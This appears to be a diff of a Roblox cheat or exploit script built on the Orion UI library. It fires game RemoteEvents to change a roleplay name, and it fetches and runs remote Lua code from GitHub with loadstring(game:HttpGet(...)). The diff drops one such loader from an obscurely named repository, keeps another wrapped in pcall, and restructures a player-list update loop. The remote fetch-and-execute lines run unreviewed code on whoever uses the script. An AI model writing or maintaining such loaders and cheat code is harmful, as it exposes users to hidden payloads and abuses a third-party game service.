@@ -70,13 +70,13 @@ local function f1(p1, key)
   return key
 end
 
-loadstring(
-  game:HttpGet("https://raw.githubusercontent.com/kigredns/testUIDK/refs/heads/main/discord.lua")
-)()
-wait(3)
-loadstring(
-  game:HttpGet("https://raw.githubusercontent.com/IceMael6/sadadadasarfFFWEEFEFSSEFES/refs/heads/main/asdsadasdasdasd.lua")
-)()
+pcall(function()
+  loadstring(
+    game:HttpGet("https://raw.githubusercontent.com/kigredns/testUIDK/refs/heads/main/discord.lua")
+  )()
+end)
+task.wait(1)
+
 args = { "RolePlayName", "「 😎 Sander XY Summer ☀️ 」" }
 replicatedStorage.RE:FindFirstChild("1RPNam1eTex1t"):FireServer(unpack(args))
 args = { [1] = "PickingRPNameColor", [2] = Color3.new(1, 1, 0) }
@@ -5959,9 +5959,15 @@ if game.placeId == 4924922222 then
 end
 
 OrionLib:Init()
-wait(0)
+task.wait(0)
 
-for i12 = 1, 100000 do
-  updatePlayersList()
-  wait(10)
+if type(updatePlayersList) ~= "function" then
+  function updatePlayersList() end
 end
+
+task.spawn(function()
+  while true do
+    pcall(updatePlayersList)
+    task.wait(10)
+  end
+end)
